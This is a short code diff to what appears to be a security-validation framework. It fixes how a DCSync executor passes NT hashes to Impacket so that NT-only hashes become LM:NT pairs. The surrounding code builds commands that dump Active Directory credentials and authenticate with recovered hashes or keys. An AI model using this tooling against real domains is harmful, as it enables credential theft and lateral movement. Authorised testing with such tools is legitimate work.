@@ -95,6 +95,11 @@ def _krbtgt_target(cfg) -> str:
     return netresolve.gc_qualify(cfg, "krbtgt")
 
 
+def _impacket_hash_pair(value: str) -> str:
+    """Impacket requires LM:NT, including the colon for an NT-only hash."""
+    return value if ":" in value else ":" + value
+
+
 class DCSyncExecutor(ValidationExecutor):
     recovers_credentials = True
     technique = "DCSYNC"
@@ -167,7 +172,7 @@ class DCSyncExecutor(ValidationExecutor):
             return argv
         if caps.get("nt_hash"):              # composed: recovered NT hash for a principal
             user = threaded_principal or cfg.username or ""
-            argv += ["-hashes", caps["nt_hash"]]
+            argv += ["-hashes", _impacket_hash_pair(caps["nt_hash"])]
             argv.append(f"{cfg.domain}/{user}@{dc_host}")
             return argv
         if caps.get("aes_key"):              # composed: recovered AES key for a principal
@@ -178,7 +183,7 @@ class DCSyncExecutor(ValidationExecutor):
         # standalone: operator-supplied credential mode (unchanged).
         user = cfg.username or ""
         if cfg.nt_hash:
-            argv += ["-hashes", cfg.nt_hash]
+            argv += ["-hashes", _impacket_hash_pair(cfg.nt_hash)]
             target = f"{cfg.domain}/{user}@{dc_host}"
         elif cfg.aes_key:
             argv += ["-aesKey", cfg.aes_key, "-k"]
